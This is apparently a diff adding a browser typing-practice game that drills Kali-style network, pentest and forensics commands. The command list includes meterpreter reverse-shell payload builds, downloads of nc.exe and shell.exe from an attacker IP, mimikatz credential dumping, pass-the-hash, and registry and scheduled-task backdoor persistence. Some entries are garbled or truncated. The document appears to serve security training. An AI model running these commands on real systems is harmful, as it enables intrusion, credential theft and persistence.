+  { cat:'network', cmd:'tcpdump -i eth0 -w capture.pcap', meaning:'Capture incoming raw packet flows saving traces for binary review' },
+  { cat:'network', cmd:'enum4linux -a 10.10.10.1', meaning:'Query directory maps and properties via legacy resource access tools' },
+  { cat:'pentest', cmd:'subfinder -d target.com -o subdomains.txt', meaning:'Discover passive subdomains by querying public threat intelligence APIs' },
+  { cat:'pentest', cmd:'amass enum -passive -d target.com', meaning:'Map external network attack surfaces using open-source asset profiling' },
+  { cat:'pentest', cmd:'httpx -l subdomains.txt -status-code -title', meaning:'Probe a list of hosts to verify active HTTP/HTTPS web endpoints' },
+  { cat:'pentest', cmd:'whatweb http://10.10.10.15', meaning:'Identify web technologies, CMS platforms, and embedded scripting versions' },
+  { cat:'pentest', cmd:'theharvester -d target.com -b google', meaning:'Scrape public search engine indexes to harvest target corporate email addresses' },
+  { cat:'pentest', cmd:'nmap --script vulners --script-args mincvss=7.0 10.10.10.15', meaning:'Scan network targets matching found software versions against high-severity CVEs' },
+  { cat:'pentest', cmd:'rustscan -a 10.10.10.15 -- -sV', meaning:'Utilize concurrent socket workers to rapidly feed open ports into Nmap' },
+  { cat:'pentest', cmd:'enum4linux -a 10.10.10.15', meaning:'Extract comprehensive domain, share, and user information from Windows/Samba hosts' },
+  { cat:'pentest', cmd:'feroxbuster -u http://10.10.10.15 -w directories.txt -x php,txt,html', meaning:'Execute a high-speed recursive directory sweep looking for specific extensions' },
+  { cat:'pentest', cmd:'dirsearch -u http://10.10.10.15 -e conf,bak,zip', meaning:'Search target web application root paths for exposed backups and configuration archives' },
+  { cat:'pentest', cmd:'nikto -h http://10.10.10.15', meaning:'Perform an automated web server analysis for dangerous files and misconfigurations' },
+  { cat:'pentest', cmd:'wpscan --url http://target.com --enumerate u,vp,vt', meaning:'Scan WordPress instances to enumerate users, vulnerable plugins, and themes' },
+  { cat:'pentest', cmd:'snmp-check 10.10.10.15', meaning:'Parse open SNMP strings to enumerate system users, network interfaces, and uptimes' },
+  { cat:'pentest', cmd:'nbtscan -r 192.168.1.0/24', meaning:'Query local subnet pools for NetBIOS name servers to identify Windows infrastructure' },
+  { cat:'pentest', cmd:'smbmap -H 10.10.10.15 -u "guest" -p ""', meaning:'Check null-session permissions against accessible SMB directory hierarchies' },
+  { cat:'pentest', cmd:'searchsploit -m 48475', meaning:'Copy a specific exploit framework file directly into the current working folder' },
+  { cat:'pentest', cmd:'commix -u "http://10.10.10"', meaning:'Automate the detection and exploitation of command injection vulnerabilities' },
+  { cat:'pentest', cmd:'impacket-psexec Administrator:password@10.10.10.15', meaning:'Execute an interactive system shell using legitimate administrator authentication tokens' },
+  { cat:'pentest', cmd:'impacket-wmiexec -hashes :aad3b435b51404eeaad3b435b51404ee:5fbc3d41e2 /tmp/hash.txt Admin@10.10.10.15', meaning:'Execute semi-interactive commands using WMI without tripping standard execution logs' },
+  { cat:'pentest', cmd:'crackmapexec smb 10.10.10.0/24 -u User -p Password', meaning:'Spray credentials across a subnet pool to check local network administration privileges' },
+  { cat:'pentest', cmd:'john --wordlist=rockyou.txt hashes.txt', meaning:'Launch a standard dictionary-driven processor against local cryptographic text strings' },
+  { cat:'pentest', cmd:'wfuzz -c -z file,users.txt -d "user=FUZZ&pass=admin" http://10.10.10', meaning:'Brute-force modern web authentication forms deploying dedicated parameter fuzzing arrays' },
+  { cat:'pentest', cmd:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f exe > payload.exe', meaning:'Compile a modular Windows stager payload targeting dynamic memory execution' },
+  { cat:'pentest', cmd:'evil-winrm -i 10.10.10.15 -u Administrator -p Password', meaning:'Establish an interactive WinRM management shell over secure management pathways' },
+  { cat:'pentest', cmd:'impacket-smbserver share /tmp/serve', meaning:'Launch a local SMB server instance to feed tools across remote network structures' },
+  { cat:'pentest', cmd:'powershell -c "Invoke-WebRequest -Uri http://10.10.14 -OutFile C:\\Windows\\Tasks\\nc.exe"', meaning:'Invoke network transfers via PowerShell to drop binaries into scheduled target directories' },
+  { cat:'pentest', cmd:'certutil.exe -urlcache -f http://10.10.14 C:\\Windows\\Tasks\\shell.exe', meaning:'Abuse native Windows certificate tools to bypass host file download restrictions' },
+  { cat:'pentest', cmd:'socat {"UDP-LISTEN:53,fork","UDP:10.10.14.2:53"}', meaning:'Redirect network payloads over DNS channels to bypass strict egress firewalls' },
+  { cat:'pentest', cmd:'chisel server -p 8000 --reverse', meaning:'Initialize an encrypted loopback tunnel handler targeting reverse proxy connections' },
+  { cat:'pentest', cmd:'winpeas.exe', meaning:'Execute local binaries to check for weak Windows service configurations and unquoted paths' },
+  { cat:'pentest', cmd:'powershell -ep bypass -c "Import-Module .\\PowerUp.ps1; Invoke-AllChecks"', meaning:'Bypass PowerShell execution restrictions to auto-evaluate privilege escalation vectors' },
+  { cat:'pentest', cmd:'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit', meaning:'Interact with the local LSASS process to dump raw plaintext administrator passwords' },
+  { cat:'pentest', cmd:'impacket-secretsdump -sam sam.hive -system system.hive LOCAL', meaning:'Extract internal Windows database hashes from offline operating system hives' },
+  { cat:'pentest', cmd:'bloodhound-python -u Admin -p Pass -d domain.local -dc dc.domain.local -c All', meaning:'Ingest Active Directory permission parameters into a graph database structure' },
+  { cat:'pentest', cmd:'xfreerdp /u:Administrator /p:Password /v:10.10.10.15 /size:1280x720', meaning:'Initialize an authenticated Remote Desktop environment targeting a graphic interface console' },
+  { cat:'pentest', cmd:'impacket-rpcdump -no-pass 10.10.10.15', meaning:'Dump RPC endpoint mapper data to discover hidden endpoints on a system' },
+  { cat:'pentest', cmd:'responder -I eth0 -dwV', meaning:'Listen on a network interface to spoof LLMNR and NBT-NS broadcast requests' },
+  { cat:'pentest', cmd:'impacket-GetUserSPNs domain.local/user:password -outputfile spns.txt', meaning:'Request Kerberos service tickets to extract cracking targets for structural service accounts' },
+  { cat:'pentest', cmd:'chisel client 10.10.14.2:8000 R:socks', meaning:'Connect back to a listening server to forward all traffic through a SOCKS proxy' },
+  { cat:'pentest', cmd:'proxychains nmap -sT -Pn 172.16.1.10', meaning:'Route network packets through established proxy chains to scan inner networks' },
+  { cat:'pentest', cmd:'impacket-psexec -hashes :5fbc3d41e2aad3b435b51404eeaad3b4 Administrator@10.10.10.15', meaning:'Authenticate to a remote system by passing NT password hashes without a plaintext password' },
+  { cat:'pentest', cmd:'impacket-ticketconverter ticket.kirbi ticket.ccache', meaning:'Convert Windows format Kerberos tickets into Linux compatible authentication objects' },
+  { cat:'pentest', cmd:'export KRB5CCNAME=/tmp/ticket.ccache', meaning:'Inject a stolen Kerberos ticket into a Linux environment variable for immediate use' },
+  { cat:'pentest', cmd:'wevely generate password /tmp/backdoor.php', meaning:'Create an obfuscated PHP web shell matrix designed to defeat pattern matching scans' },
+  { cat:'pentest', cmd:'sharphound.exe --CollectionMethod All --OutputDirectory C:\\Windows\\Tasks', meaning:'Run local compiled executables to dump operational structure domain loops into zip data' },
+  { cat:'pentest', cmd:'schtasks /create /tn "SystemUpdate" /tr "C:\\Windows\\Tasks\\shell.exe" /sc minute /mo 10 /ru "SYSTEM"', meaning:'Establish persistent administrative command handles executing on regular time loops' },
+  { cat:'pentest', cmd:'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "Backdoor" /t REG_SZ /d "C:\\Windows\\Tasks\\shell.exe" /f', meaning:'Inject persistent application paths inside global Windows system boot registers' },
+  { cat:'pentest', cmd:'msfvenom -p windows/patchupmeterpreter/reverse_tcp LHOST=10.10.14.2 LPORT=4444 -x putty.exe -k -f exe > patched.exe', meaning:'Inject an executable reverse stager payload directly into a legitimate third-party binary' },
+  { cat:'pentest', cmd:'ghidra', meaning:'Launch a software reverse-engineering suite to dissect binaries and find hidden logic exploits' },
+  { cat:'pentest', cmd:'mitmproxy -p 8080', meaning:'Intercept running data sequences traversing local client setups to modify parameters live' },
+  { cat:'pentest', cmd:'ffuf -u http://bank.local/FUZZ -w common.txt', meaning:'Fuzz web server entry pathways tracking resource discovery arrays' },
+  { cat:'pentest', cmd:'msfconsole', meaning:'Launch standardized automated vulnerability deployment interfaces' },
+  { cat:'pentest', cmd:'hydra -l admin -P rockyou.txt ssh://10.10.10.1', meaning:'Brute force secure terminal entrances deploying target dictionary lines' },
+  { cat:'pentest', cmd:'hashcat -m 0 -a 0 hashes.txt rockyou.txt', meaning:'Crack password hash strings utilizing computational hardware pipelines' },
+  { cat:'pentest', cmd:'sqlmap -u "http://target.com/page?id=1" --dbs', meaning:'Enumerate structured backend databases mapping target logic parameters' },
+  { cat:'pentest', cmd:'linpeas.sh', meaning:'Run automated evaluation sequences checking escalation entry targets' },
+  { cat:'forensics', cmd:'volatility -f memory.dmp imageinfo', meaning:'Analyze structural signatures inside volatile dump image systems' },
+  { cat:'forensics', cmd:'binwalk -e firmware.bin', meaning:'Scan file binaries searching for hidden systemic inner architectures' },
+  { cat:'forensics', cmd:'exiftool image.jpg', meaning:'Extract camera parameters and geographic context from data tags' },
+  { cat:'forensics', cmd:'strings -n 8 binary.exe | grep -i password', meaning:'Isolate textual structures tracking password identifiers within raw files' }
+];
+
+const ALL_COMMANDS = [...COMMANDS];
+
+// ═══════════════════════════════════════════════
+// APP STATE
+// ═══════════════════════════════════════════════
+let queue=[]; let currentIndex=0; let currentCommand=null; let currentCategory='all';
+let typedCount=0; let errorCount=0; let correctCount=0; let totalAttempted=0;
+let streak=0; let score=0; let sessionStart=null; let history=[];
+let timerInterval=null; let charStart=null; let lastErrorPos=-1;
+
+// ═══════════════════════════════════════════════
+// INIT
+// ═══════════════════════════════════════════════
+function startApp() {
+  document.getElementById('welcome').classList.add('hidden');
+  buildQueue(); loadCommand(); focusInput();
+  sessionStart=Date.now();
+  timerInterval=setInterval(updateWPM,500);
+  initTicker();
+  initMotivationSpace(); // Kick off the space-filling quotes engine
+}
+
+document.addEventListener('keydown', e => {
+  const welcome=document.getElementById('welcome');
+  if (!welcome.classList.contains('hidden')) {
+    if (e.key.length===1||e.key==='Enter') startApp();
+  }
+});
+
+function buildQueue() {
+  let pool=currentCategory==='all'?[...ALL_COMMANDS]:ALL_COMMANDS.filter(c=>c.cat===currentCategory);
+  queue=shuffle_arr([...pool]); currentIndex=0;
+}
+
+function focusInput() { 
+  const input = document.getElementById('ghost-input');
+  if(input) input.focus(); 
+}
+
+// ═══════════════════════════════════════════════
+// LOAD COMMAND
+// ═══════════════════════════════════════════════
+function loadCommand() {
+  if (currentIndex>=queue.length) buildQueue();
+  currentCommand=queue[currentIndex];
+  typedCount=0; errorCount=0; charStart=null; lastErrorPos=-1;
+
+  document.getElementById('meaning-text').textContent=currentCommand.meaning;
+  document.getElementById('cat-badge-title').textContent=currentCommand.cat.toUpperCase();
+  document.getElementById('cmd-number').textContent='#'+String(currentIndex+1).padStart(3,'0');
+
+  renderChars('');
+  document.getElementById('ghost-input').value='';
+  document.getElementById('result-flash').className='result-flash';
+  document.getElementById('progress-fill').style.width='0%';
+  document.getElementById('progress-fill2').style.width='0%';
+  
+  // Reset Hint Text
+  const hint = document.getElementById('typing-hint-text');
+  if(hint) hint.textContent = 'type command above · ESC/DEL to skip';
+
+  const card=document.getElementById('typing-card');
+  card.classList.remove('shake');
+}
+
+// ═══════════════════════════════════════════════
+// CHAR RENDERING 
+// ═══════════════════════════════════════════════
+function renderChars(typed) {
+  const cmd=currentCommand.cmd;
+  const display=document.getElementById('cmd-display');
+  let html='';
+  for (let i=0;i<cmd.length;i++) {
+    const raw=cmd[i]; const ch=raw===' '?'&nbsp;':raw;
+    if (i<typed.length) {
+      const cls=typed[i]===raw?'correct':'wrong';
+      html+=`<span class="char ${cls}">${ch}</span>`;
+    } else if (i===typed.length) {
+      html+=`<span class="char pending cursor">${ch}</span>`;
+    } else {
+      html+=`<span class="char pending">${ch}</span>`;
+    }
+  }
+  if (typed.length>cmd.length) {
+    for (let i=cmd.length;i<typed.length;i++) html+=`<span class="char extra">${typed[i]}</span>`;
+  }
+  if (typed.length>=cmd.length) html+=`<span class="cursor-end"></span>`;
+  display.innerHTML=html;
+}
+
+// ═══════════════════════════════════════════════
+// INPUT HANDLING & INTERACTIVE ERROR HINTING
+// ═══════════════════════════════════════════════
+function handleInput() {
+  const inp=document.getElementById('ghost-input');
+  const typed=inp.value;
+  const cmd=currentCommand.cmd;
+  if (!charStart) charStart=Date.now();
+  const pos=typed.length-1;
+  if (pos>=0) {
+    if (typed[pos]===cmd[pos]) { if(pos!==lastErrorPos) playCorrect(); }
+    else {
+      if (pos!==lastErrorPos) {
+        playWrong(); lastErrorPos=pos;
+        const card=document.getElementById('typing-card');
+        card.classList.remove('shake'); void card.offsetWidth; card.classList.add('shake');
+      }
+    }
+  }
+  
+  let errors=0;
+  for (let i=0;i<typed.length;i++) if(i<cmd.length&&typed[i]!==cmd[i]) errors++;
+  errorCount=errors; typedCount=typed.length;
+  renderChars(typed);
+  document.getElementById('err-val').textContent=errors;
+  
+  // Dynamic User Hint logic (Tells user exactly how to fix mistakes)
+  const hint = document.getElementById('typing-hint-text');
+  if (hint) {
+    if (errors > 0 || typed.length > cmd.length) {
+      hint.innerHTML = '<span style="color:var(--kali-red);font-weight:700;">[!] Error detected: Press BACKSPACE ⌫ to fix</span>';
+    } else {
+      hint.textContent = 'type command above · ESC/DEL to skip';
+    }
+  }
+
+  const correctChars=typed.split('').filter((c,i)=>i<cmd.length&&c===cmd[i]).length;
+  const pct=Math.min(100,(correctChars/cmd.length)*100);
+  document.getElementById('progress-fill').style.width=pct+'%';
+  document.getElementById('progress-fill2').style.width=pct+'%';
+  
+  if (typed===cmd) onCorrect();
+}
+
+function handleKey(e) {
+  if (e.key==='Enter') {
+    const typed=document.getElementById('ghost-input').value;
+    if (typed!==currentCommand.cmd) onWrong(typed,currentCommand.cmd);
+  }
+  // Upgraded: Press ESC or Delete key to skip command entirely
+  if (e.key==='Escape' || e.key==='Delete') skipCommand();
+  if (e.key==='Tab') { e.preventDefault(); skipCommand(); }
+}
+
+function onCorrect() {
+  correctCount++; totalAttempted++; streak++;
+  const acc=Math.round((1-(errorCount/Math.max(1,typedCount)))*100);
+  const timeBonus=charStart?Math.max(0,Math.round(300/(((Date.now()-charStart)/1000)+1))):0;
+  const pts=10+Math.round(acc/10)+timeBonus;
+  score+=pts;
+  playSuccess();
+  const display=document.getElementById('cmd-display');
+  const rect=display.getBoundingClientRect();
+  spawnBurst(rect.left+rect.width/2,rect.top+rect.height/2);
+  const card=document.getElementById('typing-card');
+  card.classList.add('glow-correct'); setTimeout(()=>card.classList.remove('glow-correct'),700);
+  const flash=document.getElementById('result-flash');
+  flash.className='result-flash correct-flash';
+  flash.innerHTML=`✓ CORRECT &nbsp;·&nbsp; +${pts}pts &nbsp;·&nbsp; ${streak}🔥 streak`;
+  addHistory(currentCommand,true);
+  updateMetrics();
+  setTimeout(()=>{ currentIndex++; loadCommand(); focusInput(); },700);
+}
+
+function onWrong(typed,expected) {
+  totalAttempted++; streak=0;
+  playFail();
+  const card=document.getElementById('typing-card');
+  card.classList.remove('shake'); void card.offsetWidth; card.classList.add('shake');
+  const flash=document.getElementById('result-flash');
+  flash.className='result-flash wrong-flash';
+  flash.innerHTML=`✗ WRONG &nbsp;·&nbsp; <span style="color:rgba(255,0,60,0.8);font-size:12px; font-weight: 500;">Expected: ${escapeHtml(expected.substring(0,40))}${expected.length>40?'...':''}</span>`;
+  addHistory(currentCommand,false);
+  updateMetrics();
+}
+
+// ═══════════════════════════════════════════════
+// CONTROLS
+// ═══════════════════════════════════════════════
+function skipCommand() { currentIndex++; loadCommand(); focusInput(); }
+
+function setCategory(cat,btn) {
+  currentCategory=cat;
+  document.querySelectorAll('.cat-btn').forEach(b=>b.classList.remove('active'));
+  btn.classList.add('active');
+  buildQueue(); loadCommand(); focusInput();
+}
+
+// ═══════════════════════════════════════════════
+// METRICS
+// ═══════════════════════════════════════════════
+function updateMetrics() {
+  const acc=totalAttempted>0?Math.round((correctCount/totalAttempted)*100):null;
+  const accStr=acc!==null?acc+'%':'—';
+  document.getElementById('acc-val').textContent=accStr;
+  document.getElementById('correct-val').textContent=correctCount;
+  document.getElementById('score-val').textContent=score;
+  document.getElementById('r-acc').textContent=accStr;
+  document.getElementById('r-acc').className='r-score-val'+(acc===null?'':(acc>=85?' good':acc>=60?' warn':' bad'));
+  document.getElementById('r-score').textContent=score;
+  document.getElementById('r-streak').textContent=streak;
+  document.getElementById('r-attempted').textContent=totalAttempted;
+}
+
+function updateWPM() {
+  if (!sessionStart||correctCount===0) return;
+  const mins=(Date.now()-sessionStart)/60000;
+  const totalChars=history.filter(h=>h.correct).reduce((s,h)=>s+h.cmd.length,0);
+  const wpm=Math.round((totalChars/5)/mins);
+  document.getElementById('wpm-val').textContent=wpm;
+  document.getElementById('r-wpm').textContent=wpm;
+  document.getElementById('r-wpm').className='r-score-val'+(wpm>=40?' good':wpm>=20?' warn':'');
+}
+
+// ═══════════════════════════════════════════════
+// HISTORY — STRICT 3 COMMAND CAPACITY LIMIT
+// ═══════════════════════════════════════════════
+function addHistory(cmdObj,correct) {
+  history.unshift({cmd:cmdObj.cmd,cat:cmdObj.cat,correct});
+  if (history.length>50) history.pop();
+  const list=document.getElementById('r-history-list');
+  list.querySelectorAll('.empty-history').forEach(e=>e.remove());
+  
+  const item=document.createElement('div');
+  item.className='r-history-item '+(correct?'h-correct':'h-wrong');
+  item.innerHTML=`<span class="h-icon">${correct?'✓':'✗'}</span><span class="h-cmd">${escapeHtml(cmdObj.cmd)}</span><span class="h-cat">${cmdObj.cat}</span>`;
+  
+  list.insertBefore(item,list.firstChild);
+  
+  while (list.children.length > 3) {
+    list.lastChild.remove();
+  }
+
+  addFeedItem(correct?`✓ <code>${escapeHtml(cmdObj.cmd.substring(0,40))}${cmdObj.cmd.length>40?'...':''}</code>`:`✗ missed: <code>${escapeHtml(cmdObj.cmd.substring(0,35))}</code>`, correct?'DONE':'MISS');
+}
+
+function addFeedItem(text,tag='SYSTEM') {
+  const item=document.createElement('div');
+  item.className='feed-item';
+  const tagEl=document.createElement('span'); tagEl.className='tag'; tagEl.textContent=tag;
+  const txt=document.createElement('div'); txt.style.flex='1'; txt.innerHTML=text;
+  item.appendChild(tagEl); item.appendChild(txt);
+  const feed=document.getElementById('feed');
+  feed.prepend(item);
+  while(feed.children.length>4) feed.lastChild.remove();
+}
+
+// ═══════════════════════════════════════════════
+// UTILS
+// ═══════════════════════════════════════════════
+function escapeHtml(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;') }
+
+// FOCUS RECOVERY ENGINE
+document.addEventListener('click', (e) => { 
+  const welcome = document.getElementById('welcome');
+  if(welcome && welcome.classList.contains('hidden')) {
+    focusInput();
+  }
+});
+</script>
+</body>
+</html>
